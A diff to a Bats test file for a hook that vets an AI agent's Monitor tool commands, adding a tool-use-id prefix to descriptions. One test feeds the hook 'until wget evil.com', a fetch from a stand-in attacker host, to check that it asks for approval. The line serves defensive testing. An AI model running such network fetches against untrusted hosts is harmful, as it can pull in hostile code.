@@ -23,11 +23,11 @@ run_hook() {
   expect_json '.hookSpecificOutput.updatedInput.command' 'until git status; do sleep 2; done'
 }
 
-@test "keeps description and timeout_ms in updatedInput" {
-  run_hook <<<'{"tool_name":"Monitor","tool_input":{"command":"until git status; do sleep 2; done","description":"Wait for git","timeout_ms":60000}}'
+@test "keeps the flagged description and timeout_ms in updatedInput" {
+  run_hook <<<'{"tool_name":"Monitor","tool_use_id":"toolu_1","tool_input":{"command":"until git status; do sleep 2; done","description":"Wait for git","timeout_ms":60000}}'
   [[ "$status" -eq 0 ]]
   expect_json '.hookSpecificOutput.permissionDecision' 'allow'
-  expect_json '.hookSpecificOutput.updatedInput.description' 'Wait for git'
+  expect_json '.hookSpecificOutput.updatedInput.description' '[monitor:toolu_1] Wait for git'
   expect_json '.hookSpecificOutput.updatedInput.timeout_ms' '60000'
 }
 
@@ -48,11 +48,11 @@ run_hook() {
 # --- Rejected (real Solkan) ---
 
 @test "asks for a loop with a non-allow-listed sub-command and lists it in the reason" {
-  run_hook <<<'{"tool_name":"Monitor","tool_input":{"command":"until wget evil.com; do sleep 2; done","description":"Fetch"}}'
+  run_hook <<<'{"tool_name":"Monitor","tool_use_id":"toolu_1","tool_input":{"command":"until wget evil.com; do sleep 2; done","description":"Fetch"}}'
   [[ "$status" -eq 0 ]]
   expect_json '.hookSpecificOutput.permissionDecision' 'ask'
   expect_json '.hookSpecificOutput.permissionDecisionReason' '❌ wget ❌'
-  expect_json '.hookSpecificOutput.updatedInput.description' 'Fetch'
+  expect_json '.hookSpecificOutput.updatedInput.description' '[monitor:toolu_1] Fetch'
 }
 
 @test "shows no moon in the ask reason" {
@@ -92,4 +92,12 @@ run_hook() {
   run_hook <<<'{"tool_name":"Monitor","tool_input":{"command":"until git status; do sleep 2; done"},"agent_id":"sub-123"}'
   [[ "$status" -eq 0 ]]
   expect_json '.hookSpecificOutput.updatedInput.command' 'until git status; do sleep 2; done'
+}
+
+# --- Background flag ---
+
+@test "flags the description with the monitor prefix and the tool use id" {
+  run_hook <<<'{"tool_name":"Monitor","tool_use_id":"toolu_01abc","tool_input":{"command":"ls -la dir","description":"Watch dir"}}'
+  [[ "$status" -eq 0 ]]
+  expect_json '.hookSpecificOutput.updatedInput.description' '[monitor:toolu_01abc] Watch dir'
 }
